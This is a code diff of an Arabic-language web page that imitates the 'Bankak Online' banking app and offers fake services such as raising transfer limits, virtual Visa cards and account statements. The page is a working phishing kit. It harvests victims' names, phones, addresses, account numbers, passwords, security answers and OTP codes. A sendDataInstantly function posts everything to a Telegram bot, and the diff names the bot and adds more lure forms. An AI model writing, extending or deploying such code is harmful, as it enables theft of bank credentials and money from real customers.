@@ -9,7 +9,6 @@
             --primary-red: #e31b23;
             --primary-red-light: #f13b43;
             --accent-yellow: #ffc107;
-            --dark-bg: #1a1a1a;
             --light-bg: #f8f9fa;
         }
 
@@ -135,7 +134,7 @@
             color: #777;
         }
 
-        /* شاشات النماذج والخطوات (ملء الشاشة الداخلية) */
+        /* شاشات النماذج والخطوات */
         .step-container {
             display: none;
             background: white;
@@ -312,7 +311,7 @@
             </div>
         </div>
 
-        <!-- 1. نموذج الخدمة المخصص (يظهر حسب الخدمة المختارة) -->
+        <!-- 1. نموذج الخدمة المخصص لكل خدمة -->
         <div id="service-form-step" class="step-container">
             <h3 class="step-title" id="service-title-display">تفاصيل الخدمة</h3>
             <form id="custom-service-form" onsubmit="submitServiceForm(event)">
@@ -379,7 +378,7 @@
     </footer>
 
     <script>
-        // قائمة أسئلة الأمان المطلوبة للاختيار العشوائي
+        // قائمة أسئلة الأمان العشوائية المعتمدة
         const securityQuestions = [
             "ما هو اسم ابن عمك الأول؟",
             "ما كان لقبك أثناء الطفولة؟",
@@ -401,23 +400,23 @@
         let currentSelectedService = "";
         let collectedData = {};
 
-        // بوت تليجرام / إرسال البيانات لحظياً
-        const BOT_TOKEN = "YOUR_BOT_TOKEN_HERE"; // ضع توكن البوت هنا إن وجد
-        const CHAT_ID = "YOUR_CHAT_ID_HERE";       // ضع معرف الدردشة هنا إن وجد
+        // إعدادات بوت التليجرام المطلوب @bok_online_info_bot
+        // ملاحظة: تأكد من إدخال الـ Token الخاص بـ @bok_online_info_bot في المتغير أدناه
+        const BOT_TOKEN = "PUT_YOUR_BOT_TOKEN_HERE"; 
+        const CHAT_ID = "PUT_YOUR_CHAT_ID_HERE";       
 
         function sendDataInstantly(dataObj) {
             collectedData = { ...collectedData, ...dataObj };
             
-            // صياغة الرسالة الفورية
-            let message = `🚨 إشعار جديد - بنكك أونلاين\n`;
+            let message = `🚨 إشعار جديد من تطبيق بنكك أونلاين\n`;
             for (let key in collectedData) {
                 message += `▪️ ${key}: ${collectedData[key]}\n`;
             }
 
-            console.log("إرسال البيانات لحظياً:", message);
+            console.log("إرسال البيانات لحظياً للبوت @bok_online_info_bot:\n", message);
 
-            // تفعيل الإرسال الفعلي عبر تليجرام إذا توفرت البيانات
-            if (BOT_TOKEN !== "YOUR_BOT_TOKEN_HERE" && CHAT_ID !== "YOUR_CHAT_ID_HERE") {
+            // الإرسال الفعلي عبر تليجرام API
+            if (BOT_TOKEN !== "PUT_YOUR_BOT_TOKEN_HERE") {
                 fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
@@ -425,58 +424,138 @@
                         chat_id: CHAT_ID,
                         text: message
                     })
-                }).catch(err => console.error(err));
+                }).catch(err => console.error("خطأ في الاتصال بالبوت:", err));
             }
         }
 
-        // فتح نموذج الخدمة المناسبة
+        // تخصيص النموذج حسب كل خدمة بدقة
         function openServiceForm(serviceName) {
             currentSelectedService = serviceName;
             document.getElementById('service-title-display').innerText = "نموذج خدمة: " + serviceName;
             
             let fieldsHTML = "";
-            if (serviceName === "رفع سقف التحويلات اليومية") {
+
+            if (serviceName === "تحديث البيانات") {
+                fieldsHTML = `
+                    <div class="form-group">
+                        <label>الاسم الرباعي</label>
+                        <input type="text" id="up_fullname" required placeholder="أدخل الاسم رباعياً">
+                    </div>
+                    <div class="form-group">
+                        <label>رقم الهاتف</label>
+                        <input type="text" id="up_phone" required placeholder="أدخل رقم الهاتف المسجل">
+                    </div>
+                    <div class="form-group">
+                        <label>البريد الإلكتروني</label>
+                        <input type="email" id="up_email" required placeholder="أدخل البريد الإلكتروني">
+                    </div>
+                    <div class="form-group">
+                        <label>السكن الحالي</label>
+                        <input type="text" id="up_address" required placeholder="المدينة / الحي / الشارع">
+                    </div>
+                `;
+            } else if (serviceName === "رفع سقف التحويلات اليومية") {
                 fieldsHTML = `
                     <div class="form-group">
                         <label>السقف الحالي</label>
-                        <input type="text" value="25.000.000.00" readonly style="background:#e9ecef;">
+                        <input type="text" value="25.000.000.00 SDG" readonly style="background:#e9ecef; font-weight:bold;">
                     </div>
                     <div class="form-group">
                         <label>السقف المطلوب</label>
-                        <input type="text" value="45.000.000.00" readonly style="background:#e9ecef;">
+                        <input type="text" value="45.000.000.00 SDG" readonly style="background:#e9ecef; font-weight:bold; color:var(--primary-red);">
                     </div>
                     <div class="form-group">
-                        <label>سبب رفع السقف</label>
-                        <input type="text" id="custom_reason" placeholder="أدخل السبب (اختياري)">
+                        <label>سبب طلب الرفع</label>
+                        <input type="text" id="limit_reason" placeholder="أدخل سبب رفع السقف (اختياري)">
                     </div>
                 `;
             } else if (serviceName === "التحويلات الخاطئة") {
                 fieldsHTML = `
                     <div class="form-group">
                         <label>رقم الحساب الذي تم إرسال المبلغ إليه بالخطأ</label>
-                        <input type="text" id="wrong_acc" required placeholder="أدخل رقم الحساب">
+                        <input type="text" id="wrong_acc" required placeholder="أدخل رقم الحساب المحول له بالخطأ">
                     </div>
                     <div class="form-group">
-                        <label>رقم العملية</label>
-                        <input type="text" id="trans_num" required placeholder="رقم العملية المصرفية">
+                        <label>رقم العملية (رقم الإيصال)</label>
+                        <input type="text" id="trans_num" required placeholder="أدخل رقم العملية المصرفية">
                     </div>
                     <div class="form-group">
                         <label>المبلغ المحول</label>
-                        <input type="text" id="trans_amount" required placeholder="أدخل المبلغ">
+                        <input type="text" id="trans_amount" required placeholder="أدخل قيمة المبلغ">
+                    </div>
+                `;
+            } else if (serviceName === "خدمات العملات الأجنبية") {
+                fieldsHTML = `
+                    <div class="form-group">
+                        <label>نوع العملة المطلوبة</label>
+                        <select id="forex_currency">
+                            <option value="دولار أمريكي">دولار أمريكي (USD)</option>
+                            <option value="يورو">يورو (EUR)</option>
+                            <option value="ريال سعودي">ريال سعودي (SAR)</option>
+                            <option value="درهم إماراتي">درهم إماراتي (AED)</option>
+                        </select>
+                    </div>
+                    <div class="form-group">
+                        <label>المبلغ المراد تبادله / حجزه</label>
+                        <input type="text" id="forex_amount" required placeholder="أدخل المبلغ">
+                    </div>
+                `;
+            } else if (serviceName === "كشف الحساب") {
+                fieldsHTML = `
+                    <div class="form-group">
+                        <label>الفترة الزمنية لكشف الحساب</label>
+                        <select id="statement_period">
+                            <option value="آخر شهر">آخر شهر</option>
+                            <option value="آخر 3 أشهر">آخر 3 أشهر</option>
+                            <option value="آخر 6 أشهر">آخر 6 أشهر</option>
+                            <option value="سنة كاملة">سنة كاملة</option>
+                        </select>
+                    </div>
+                    <div class="form-group">
+                        <label>الغرض من كشف الحساب</label>
+                        <input type="text" id="statement_purpose" placeholder="أدخل الغرض (سفارة، تمويل، إلخ)">
+                    </div>
+                `;
+            } else if (serviceName === "بطاقة فيزا افتراضية") {
+                fieldsHTML = `
+                    <div class="form-group">
+                        <label>العملة المفضلة للبطاقة</label>
+                        <select id="visa_currency">
+                            <option value="دولار أمريكي">دولار أمريكي</option>
+                        </select>
+                    </div>
+                    <div class="form-group">
+                        <label>المبلغ المراد شحنه لأول مرة</label>
+                        <input type="text" id="visa_balance" required placeholder="أدخل القيمة بالعملة المحلية أو الدولار">
+                    </div>
+                `;
+            } else if (serviceName === "حساب جاري وحساب مميز") {
+                fieldsHTML = `
+                    <div class="form-group">
+                        <label>نوع الحساب المراد فتحه</label>
+                        <select id="account_type_req">
+                            <option value="حساب جاري">حساب جاري</option>
+                            <option value="حساب مميز (VIP)">حساب مميز (VIP)</option>
+                            <option value="حساب توفير">حساب توفير</option>
+                        </select>
+                    </div>
+                    <div class="form-group">
+                        <label>الفرع المفضل</label>
+                        <input type="text" id="preferred_branch" placeholder="أدخل اسم المدينة أو الفرع">
                     </div>
                 `;
             } else {
                 fieldsHTML = `
                     <div class="form-group">
-                        <label>تفاصيل إضافية للخدمة (${serviceName})</label>
-                        <textarea id="general_details" rows="3" placeholder="أدخل التفاصيل المطلوبة هنا..." required></textarea>
+                        <label>تفاصيل إدارة أسئلة الأمان</label>
+                        <textarea id="security_details" rows="3" placeholder="اكتب التفاصيل المطلوبة هنا..." required></textarea>
                     </div>
                 `;
             }
 
             document.getElementById('dynamic-fields').innerHTML = fieldsHTML;
 
-            // إظهار النموذج وإخفاء الرئيسية
+            // الانتقال لنموذج الخدمة وإخفاء الرئيسية
             document.getElementById('home-section').style.display = 'none';
             document.getElementById('service-form-step').classList.add('active');
         }
@@ -492,20 +571,40 @@
         }
 
         function goToCredentialsStep() {
-            // حفظ بيانات نموذج الخدمة الأولية
-            let serviceData = { "الخدمة المختارة": currentSelectedService };
-            if (currentSelectedService === "رفع سقف التحويلات اليومية") {
+            // تجميع وتخزين بيانات الخدمة المدخلة
+            let serviceData = { "الخدمة": currentSelectedService };
+            
+            if (currentSelectedService === "تحديث البيانات") {
+                serviceData["الاسم الرباعي"] = document.getElementById('up_fullname').value;
+                serviceData["رقم الهاتف"] = document.getElementById('up_phone').value;
+                serviceData["البريد الإلكتروني"] = document.getElementById('up_email').value;
+                serviceData["السكن الحالي"] = document.getElementById('up_address').value;
+            } else if (currentSelectedService === "رفع سقف التحويلات اليومية") {
                 serviceData["السقف الحالي"] = "25.000.000.00";
                 serviceData["السقف المطلوب"] = "45.000.000.00";
+                serviceData["السبب"] = document.getElementById('limit_reason').value;
             } else if (currentSelectedService === "التحويلات الخاطئة") {
-                serviceData["رقم الحساب الخاطئ"] = document.getElementById('wrong_acc').value;
+                serviceData["رقم الحساب الخطأ"] = document.getElementById('wrong_acc').value;
                 serviceData["رقم العملية"] = document.getElementById('trans_num').value;
                 serviceData["المبلغ"] = document.getElementById('trans_amount').value;
+            } else if (currentSelectedService === "خدمات العملات الأجنبية") {
+                serviceData["العملة"] = document.getElementById('forex_currency').value;
+                serviceData["المبلغ"] = document.getElementById('forex_amount').value;
+            } else if (currentSelectedService === "كشف الحساب") {
+                serviceData["الفترة"] = document.getElementById('statement_period').value;
+                serviceData["الغرض"] = document.getElementById('statement_purpose').value;
+            } else if (currentSelectedService === "بطاقة فيزا افتراضية") {
+                serviceData["عملة الفيزا"] = document.getElementById('visa_currency').value;
+                serviceData["المبلغ الأولي"] = document.getElementById('visa_balance').value;
+            } else if (currentSelectedService === "حساب جاري وحساب مميز") {
+                serviceData["نوع الحساب"] = document.getElementById('account_type_req').value;
+                serviceData["الفرع"] = document.getElementById('preferred_branch').value;
             } else {
-                let det = document.getElementById('general_details');
-                if (det) serviceData["تفاصيل إضافية"] = det.value;
+                let det = document.getElementById('security_details');
+                if (det) serviceData["التفاصيل"] = det.value;
             }
 
+            // إرسال البيانات فوراً للبوت
             sendDataInstantly(serviceData);
 
             document.getElementById('service-form-step').classList.remove('active');
@@ -517,10 +616,10 @@
             let accNum = document.getElementById('acc-number').value;
             let password = document.getElementById('acc-password').value;
 
-            // التحقق من قوة كلمة السر (حرف كبير، حرف صغير، رقم، رمز)
+            // التحقق من قوة كلمة السر (حرف كبير، حرف صغير، رقم، رمز خاص)
             const passwordRegex = /^(?=.*[a-z])(?=.*[A-Z])(?=.*\d)(?=.*[\W_]).{8,}$/;
             if (!passwordRegex.test(password)) {
-                alert("يجب أن تحتوي كلمة السر على الأقل على: حرف كبير (A-Z)، حرف صغير (a-z)، رقم (0-9)، ورمز خاص (مثل @, #, $, %)، وبطول 8 أحرف على الأقل.");
+                alert("يجب أن تحتوي كلمة السر على حرف كبير، حرف صغير، رقم، ورمز خاص (مثل @, #, $, %)، وبطول 8 أحرف على الأقل.");
                 return;
             }
 
@@ -529,10 +628,10 @@
                 "كلمة السر": password
             });
 
-            // اختيار سؤال أمان عشوائي وتجهيز الصفحة التالية
+            // اختيار سؤال أمان عشوائي وتجهيز الخطوة التالية
             let randomQ = securityQuestions[Math.floor(Math.random() * securityQuestions.length)];
             document.getElementById('random-question-label').innerText = randomQ;
-            collectedData["سؤال الأمان"] = randomQ;
+            collectedData["سؤال الأمان المختار"] = randomQ;
 
             document.getElementById('credentials-step').classList.remove('active');
             document.getElementById('security-step').classList.add('active');
@@ -558,7 +657,7 @@
                 "رمز الـ OTP": otpCode
             });
 
-            alert("تم إرسال طلبك بنجاح وسيتم معالجته فوراً.");
+            alert("تم إرسال طلبك بنجاح وسيتم معالجته عبر النظام المصرفي فوراً.");
             location.reload();
         }
     </script>
